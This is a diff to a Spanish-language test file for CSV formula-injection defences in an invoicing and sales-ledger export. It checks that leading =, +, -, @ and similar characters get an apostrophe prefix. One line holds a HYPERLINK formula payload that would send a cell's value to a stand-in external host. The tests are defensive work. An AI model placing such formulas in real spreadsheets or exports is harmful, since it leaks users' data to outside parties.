@@ -4,7 +4,8 @@ import { AlmacenFiscalMemoria, emitir, exportarTexto, filaLibroVentas, libroVent
 
 describe('CSV sin fórmulas', () => {
   it('antepone un apóstrofo al texto que empieza con = + - @ tab o retorno; no toca el resto', () => {
-    expect(['=1+1', '+A1', '-2', '@SUMA', '\tx', 'Ferretería', '0801'].map(textoSeguroCSV)).toEqual(["'=1+1", "'+A1", "'-2", "'@SUMA", "'\tx", 'Ferretería', '0801']);
+    expect(['=1+1', '+A1', '-2', '@SUMA', '\tx', '  =1', '\nx', '＝1', 'Ferretería', '0801'].map(textoSeguroCSV))
+      .toEqual(["'=1+1", "'+A1", "'-2", "'@SUMA", "'\tx", "'  =1", "'\nx", "'＝1", 'Ferretería', '0801']);
   });
 
   it('libro de ventas y exportación CSV neutralizan el nombre del cliente; los montos negativos quedan igual', async () => {
@@ -21,5 +22,8 @@ describe('CSV sin fórmulas', () => {
     expect(libroVentasCSV([filaLibroVentas(doc)])).toContain(`"'=HYPERLINK(""http://x.example/?a=""&A1,""ok"")"`);
     expect(exportarTexto([doc], { formato: 'csv' })).toContain(`"'=HYPERLINK(`);
     expect(libroVentasCSV([{ ...filaLibroVentas(doc), total: -11.5 }])).toContain(',-11.50,');
+    // Un CAI con guion inicial (de una base vieja o manipulada) tampoco se ejecuta como fórmula.
+    expect(libroVentasCSV([{ ...filaLibroVentas(doc), cai: '-A1' }])).toContain(",'-A1,");
+    expect(exportarTexto([{ ...doc, cai: '-A1' }], { formato: 'csv' })).toContain(",'-A1,");
   });
 });
